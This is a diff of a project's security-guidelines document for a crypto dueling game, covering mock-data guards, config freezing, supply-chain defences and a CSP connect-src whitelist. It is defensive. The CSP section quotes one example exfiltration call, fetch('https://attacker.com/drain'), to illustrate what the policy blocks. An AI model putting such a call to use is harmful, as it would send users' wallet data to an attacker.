@@ -322,179 +322,139 @@ the first handshake message.
 
 ## Mock Data Isolation
 
-Mock files (fake balances, fixture duel results, test VRF seeds) **must never execute
-in production**. A single leaked mock can show players fake balances or fabricated
-duel outcomes.
-
-### `assertMockMode()` Guard
-
-Every file that contains mock or fixture data must call this function **at module
-scope** — not inside a function, not behind a flag. Module-scope execution means
-the guard runs the instant the module is imported.
+Mock files (fake balances, fixture duel results, test VRF seeds) **must never execute in production**. Every mock file must call `assertMockMode()` at **module scope** (not inside a function):
 
 ```ts
 // packages/shared/src/testing/assert-mock-mode.ts
 export const assertMockMode = (): void => {
   if (process.env.NODE_ENV === 'production') {
-    throw new Error(
-      'Mock data loaded in production — this is a critical security violation'
-    );
+    throw new Error('Mock data loaded in production — critical security violation');
   }
 };
 ```
 
-Usage in any mock file:
+**Where**: `__mocks__/*.ts`, `**/fixtures/*.ts`, `**/test-data/*.ts`, any file exporting `MOCK_`/`FAKE_`/`STUB_` values.
 
-```ts
-// apps/worker/src/duels/__mocks__/mock-duel-results.ts
-import { assertMockMode } from '@cryptoduels/shared/testing/assert-mock-mode';
+**CI check**: grep mock files for `assertMockMode()` — fail build if missing.
 
-assertMockMode(); // module-scope — runs on import
-
-export const MOCK_DUEL_RESULTS = [
-  { duelId: '0x01', winner: '0xAAA...', seed: 42n },
-  // ...
-];
-```
-
-### Where to Call It
-
-| File pattern | Examples |
-|-------------|---------|
-| `__mocks__/*.ts` | Mock WS messages, mock player states |
-| `**/fixtures/*.ts` | Test fixtures for duel resolution, VRF seeds |
-| `**/test-data/*.ts` | Mock USDC balances, mock tier configs for tests |
-| Any file exporting hardcoded test values | `MOCK_BALANCES`, `FAKE_VRF_SEED`, `STUB_GAME_RESULT` |
-
-### Build-Time CI Verification
-
-Add a grep-based check to the CI pipeline that fails if any mock file forgets
-the guard:
-
-```bash
-#!/usr/bin/env bash
-# scripts/check-mock-guards.sh
-
-MOCK_FILES=$(grep -rl --include="*.ts" --include="*.tsx" \
-  -e "MOCK_" -e "FAKE_" -e "STUB_" -e "fixture" \
-  apps/ packages/ \
-  | grep -iE '(__mocks__|fixtures|test-data|\.mock\.|\.stub\.)') || true
-
-MISSING=0
-for f in $MOCK_FILES; do
-  if ! grep -q "assertMockMode()" "$f"; then
-    echo "ERROR: $f missing assertMockMode() call"
-    MISSING=$((MISSING + 1))
-  fi
-done
-
-if [ "$MISSING" -gt 0 ]; then
-  echo "FAILED: $MISSING mock file(s) without assertMockMode()"
-  exit 1
-fi
-echo "OK: all mock files have assertMockMode()"
-```
-
-### Anti-Pattern: Conditional Dynamic Imports
-
-```ts
-// BAD — tree-shaking cannot guarantee this is eliminated
-const mocks = process.env.NODE_ENV !== 'production'
-  ? await import('./mock-balances')
-  : null;
-```
-
-Dynamic imports guarded by runtime conditions are **not** reliably tree-shaken.
-Bundlers may include the module in the production bundle anyway, depending on
-the chunking strategy. The `assertMockMode()` module-scope guard is the only
-reliable defense — even if the import leaks through, the guard throws before
-any mock data is exposed.
+**Anti-pattern**: `process.env.NODE_ENV !== 'production' ? await import('./mocks') : null` — dynamic imports are NOT reliably tree-shaken. The module-scope guard is the only reliable defense.
 
 ## Static Config Freezing
 
-Game registries, tier configs, and fee tables are static objects that should
-**never change at runtime**. Without freezing, a player could open the browser
-console and mutate exported config objects:
+Game registries, tier configs, fee tables, contract addresses — use `Object.freeze()` + `as const` at point of definition. Without freezing, a player can mutate exported objects via browser console (`FEE_TABLE.tier1.bps = 0`).
 
-```ts
-// Attack: player opens DevTools
-window.__GAME_REGISTRY__.coinflip.maxBet = 999999;
-```
+For nested objects, use a recursive `deepFreeze()` utility (`Object.freeze()` is shallow).
 
-### Pattern: Freeze + `as const`
-
-```ts
-// packages/shared/src/config/game-registry.ts
-export const GAME_REGISTRY = Object.freeze({
-  coin_flip: { minTier: 1, maxTier: 5, resolverType: 'vrf' },
-  dice:      { minTier: 1, maxTier: 5, resolverType: 'vrf' },
-  higher_lower: { minTier: 1, maxTier: 3, resolverType: 'vrf' },
-} as const);
-```
-
-`Object.freeze()` makes properties non-writable and non-configurable at runtime.
-`as const` gives TypeScript the narrowest possible types at compile time. Use both
-together for defense-in-depth.
-
-### Deep Freeze Utility
-
-`Object.freeze()` is shallow — nested objects remain mutable. Use a recursive
-deep freeze for config objects with nested structures:
-
-```ts
-// packages/shared/src/utils/deep-freeze.ts
-export function deepFreeze<T extends Record<string, unknown>>(obj: T): Readonly<T> {
-  Object.freeze(obj);
-  for (const value of Object.values(obj)) {
-    if (value !== null && typeof value === 'object' && !Object.isFrozen(value)) {
-      deepFreeze(value as Record<string, unknown>);
-    }
-  }
-  return obj;
-}
-```
-
-Usage:
-
-```ts
-// packages/shared/src/config/tier-config.ts
-import { deepFreeze } from '@cryptoduels/shared/utils/deep-freeze';
-
-export const TIER_CONFIG = deepFreeze({
-  1: { entryAmount: 1_000_000n, feeBps: 500, label: '1 USDC' },
-  2: { entryAmount: 5_000_000n, feeBps: 400, label: '5 USDC' },
-  3: { entryAmount: 10_000_000n, feeBps: 300, label: '10 USDC' },
-  4: { entryAmount: 25_000_000n, feeBps: 250, label: '25 USDC' },
-  5: { entryAmount: 50_000_000n, feeBps: 200, label: '50 USDC' },
-} as const);
-```
-
-### What to Freeze
-
-| Config object | Location |
-|--------------|----------|
+| Config to freeze | Location |
+|-----------------|----------|
 | Game registry | `packages/shared/src/config/game-registry.ts` |
-| Tier config (entry amounts, fees) | `packages/shared/src/config/tier-config.ts` |
-| Fee tables (bps per tier) | `packages/shared/src/config/fee-tables.ts` |
+| Tier config | `packages/shared/src/config/tier-config.ts` |
+| Fee tables | `packages/shared/src/config/fee-tables.ts` |
 | Contract addresses | `packages/shared/src/config/addresses.ts` |
 | WS message type enums | `packages/shared/src/ws/message-types.ts` |
 
-### Anti-Pattern: Mutable Config Exports
+## Supply Chain Defense
 
-```ts
-// BAD — any consumer (or browser console) can mutate this
-export const FEE_TABLE = {
-  tier1: { bps: 500 },
-  tier2: { bps: 400 },
-};
+A compromised dependency can drain every connected wallet. The Ledger Connect Kit hack (Dec 2023, ~$600K stolen) started with a compromised npm account that published a version containing a wallet drainer. CryptoDuels handles real money — supply chain is a critical attack surface.
 
-// Later, in a malicious console or buggy code:
-FEE_TABLE.tier1.bps = 0; // zero fees — platform loses revenue
+### Pin Critical Web3 Dependencies
+
+**Exact versions (no `^`) for any package that touches private keys, signatures, or wallet connections:**
+
+```jsonc
+// package.json — these MUST be pinned
+{
+  "viem": "2.31.1",           // NOT "^2.31.1"
+  "wagmi": "2.15.4",          // NOT "^2.15.4"
+  "@sky-mavis/tanto-widget": "0.5.0"  // NOT "^0.5.0"
+}
 ```
 
-Always freeze config objects at the point of definition. The cost is zero at
-runtime (one-time freeze on module load) and prevents an entire class of
-mutation bugs and client-side tampering.
+**Why**: A `^` range auto-installs patch/minor updates. If the package's npm account is compromised, `pnpm install` on the next deploy silently pulls the malicious version. Pinning forces explicit, reviewable upgrades.
+
+**Other deps** (React, Tailwind, Zod, etc.) can use `^` — they don't handle keys/signatures and are harder to weaponize.
+
+### CI Audit Gate
+
+```bash
+# Add to CI pipeline (when CI exists)
+pnpm audit --audit-level=high
+```
+
+If any dependency has a HIGH or CRITICAL advisory, the pipeline fails. This catches known vulnerabilities before deploy — not zero-days, but covers the common case.
+
+### Real-Time Monitoring
+
+- **Socket.dev GitHub App**: installs in 2 minutes, comments on PRs when a dependency introduces a known supply chain risk (typosquatting, install scripts, obfuscated code, maintainer takeover). Free for open source, paid for private repos.
+- Reviews new and updated deps automatically — catches what `pnpm audit` misses (audit only covers CVEs, not behavioral risks).
+
+### Lockfile Policy
+
+- `pnpm-lock.yaml` is **ALWAYS committed** — never in `.gitignore`
+- The lockfile pins exact resolved versions for the entire dependency tree
+- Without it, `pnpm install` resolves fresh versions → supply chain risk window
+- CI should use `pnpm install --frozen-lockfile` to fail if lockfile is out of sync
+
+### Suspicious Transitive Dependency Audit
+
+When reviewing dependency changes (Dependabot PRs, manual upgrades):
+
+```bash
+# Check why a suspicious package is in the tree
+pnpm why <package-name>
+
+# Example: unexpected crypto package appeared
+pnpm why crypto-browserify
+```
+
+Look for: packages with install scripts (`preinstall`, `postinstall`), packages with very few downloads, packages that changed maintainer recently, packages with obfuscated code.
+
+---
+
+## connect-src Whitelist
+
+The CSP `connect-src` directive controls which URLs the browser can fetch/connect to. For a Web3 app that handles real money, this is the last line of defense against injected drainer scripts that try to exfiltrate data to attacker-controlled servers.
+
+### Allowed Origins (Production)
+
+```
+connect-src 'self' wss://ws.cryptoduels.gg https://api-gateway.skymavis.com https://*.sentry.io
+```
+
+| Origin | Purpose |
+|--------|---------|
+| `'self'` | Same-origin API calls, static assets |
+| `wss://ws.cryptoduels.gg` | Worker WebSocket (matchmaking, game state) |
+| `https://api-gateway.skymavis.com` | Ronin RPC via Sky Mavis gateway |
+| `https://*.sentry.io` | Error tracking |
+
+**Everything else is blocked.** If an XSS payload or compromised dependency tries to `fetch('https://attacker.com/drain')`, the browser refuses the request.
+
+### Implementation
+
+In the CSP builder (`buildCsp` function in `proxy.ts`):
+
+```ts
+const connectSrc = [
+  "'self'",
+  process.env.NEXT_PUBLIC_WS_URL!,        // wss://ws.cryptoduels.gg
+  'https://api-gateway.skymavis.com',      // Ronin RPC
+  'https://*.sentry.io',                   // Error tracking
+].join(' ');
+```
+
+### Development Override
+
+In dev, also allow `ws://localhost:*` and `http://localhost:*` for local worker and HMR. Never allow `*` or `https:` (wildcard scheme) — defeats the purpose entirely.
+
+### When Adding New Services
+
+If a new third-party service needs browser connectivity (analytics, feature flags, etc.):
+1. Add the exact origin to the CSP builder
+2. Document why it's needed in this section
+3. Prefer server-side proxying over direct browser→third-party connections
+
+---
 
 ## Reference Map
 
